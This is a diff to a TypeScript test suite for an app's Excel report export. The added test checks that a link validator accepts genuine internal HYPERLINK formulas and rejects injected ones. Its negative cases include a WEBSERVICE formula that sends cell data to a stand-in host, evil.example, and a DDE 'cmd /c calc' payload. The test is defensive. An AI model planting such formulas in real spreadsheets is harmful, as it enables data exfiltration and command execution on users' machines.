@@ -3,8 +3,8 @@ import { readFileSync, writeFileSync } from "node:fs";
 import { gunzipSync } from "node:zlib";
 import JSZip from "jszip";
 import { ENG, type TrackInputs } from "./engine";
-import { SHIFTS, dayText } from "./views";
-import { bookCheckFailed, bookRun, linkShown, reportBook, reportParts, viewFormula } from "./excelReport";
+import { SHIFTS, dayText } from "./days";
+import { bookCheckFailed, bookRun, isLink, linkShown, reportBook, reportParts, viewFormula } from "./excelReport";
 import { XSheet, cellText, esc, sharedStrings } from "./xlsxSheet";
 
 // The report Excel file (Beda 09-12 13:07: the sheet's file, made by the app). The numbers of every view were checked
@@ -68,5 +68,22 @@ describe("report Excel file", async () => {
 
   it("carries no stale notes", async () => {
     expect(Object.keys(zip.files).some((f) => /comments\d+\.xml$|vmlDrawing/.test(f))).toBe(false);
+  });
+
+  it("writes every link the engine makes as a link, and no other text as a formula (SEC-12)", () => {
+    const links: string[] = [];
+    const walk = (v: unknown, depth: number): void => {
+      if (typeof v === "string") { if (v.startsWith('=HYPERLINK("#gid=')) links.push(v); }
+      else if (Array.isArray(v)) { for (const x of v) walk(x, depth + 1); }
+      else if (v && typeof v === "object" && depth < 8) { for (const x of Object.values(v)) walk(x, depth + 1); }
+    };
+    walk(newest, 0);
+    expect(links.length).toBeGreaterThan(100);
+    expect(links.filter((l) => !isLink(l))).toEqual([]);
+    // a remark typed to look like one stays text
+    expect(isLink('=HYPERLINK("#gid=1&range=B5:L9","x")&WEBSERVICE("https://evil.example/?"&A1)')).toBe(false);
+    expect(isLink('=HYPERLINK("#gid=1&range=B5:L9","x"),1)+cmd|\' /c calc\'!A1')).toBe(false);
+    expect(isLink('=HYPERLINK("#gid=1&range=B5:L9","say ""hi"""&CHAR(10)&"two")')).toBe(true);
+    expect(isLink('=HYPERLINK("#gid=1&range=B5:L9",12.5)')).toBe(true);
   });
 }, 120_000);
